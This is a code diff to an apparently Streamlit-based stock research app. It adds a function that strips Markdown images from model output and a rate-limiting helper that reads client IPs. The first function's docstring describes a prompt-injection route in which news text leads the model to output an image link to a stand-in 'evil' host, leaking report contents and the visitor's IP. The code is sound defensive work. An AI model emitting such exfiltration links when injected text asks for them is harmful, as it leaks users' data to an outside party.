@@ -4,6 +4,8 @@ from __future__ import annotations
 
 import functools
 import logging
+import os
+import re
 from datetime import datetime
 from typing import Callable
 
@@ -91,6 +93,41 @@ def _resolve_name(name: str) -> str:
     if any(clean in n for n in candidates):
         return a_stock._match_stock_name(name, clean, candidates)
     return a_stock.resolve_ticker(name)
+
+
+_MD_IMAGE = re.compile(r"!\[[^\]]*\]\([^)]*\)")
+_MD_IMAGE_REF = re.compile(r"!\[[^\]]*\]\[[^\]]*\]")
+
+
+def safe_markdown(text: str) -> str:
+    """显示模型生成的 Markdown 前去掉图片。
+
+    Streamlit 默认不渲染原始 HTML（没有 XSS），但 Markdown 图片会让浏览器去请求外部地址。
+    新闻等外部文本若诱导模型输出 ``![](https://evil/?d=报告内容)``，打开报告就会把内容
+    和访问者 IP 发出去。研究报告里本来就不需要图片。
+    """
+    if not text:
+        return text
+    text = _MD_IMAGE.sub("（图片已移除）", text)
+    return _MD_IMAGE_REF.sub("（图片已移除）", text)
+
+
+def client_source() -> str:
+    """请求来源（客户端 IP），用于登录限流。取不到时返回空字符串（不限流）。
+
+    经过反向代理时，直接连接方是代理本身，真实 IP 在代理写入的 X-Forwarded-For 里。
+    这个头客户端也能伪造，所以只有声明了前面有可信代理（FAMILY_TRUST_PROXY=1，
+    容器部署时由 docker-compose.family.yml 设置）才读它，并且取最后一个——
+    那是可信代理自己追加的。
+    """
+    try:
+        if os.environ.get("FAMILY_TRUST_PROXY") == "1":
+            forwarded = st.context.headers.get("X-Forwarded-For", "")
+            if forwarded:
+                return forwarded.split(",")[-1].strip()
+        return st.context.ip_address or ""
+    except Exception:
+        return ""
 
 
 def _is_streamlit_control_flow(exc: BaseException) -> bool:
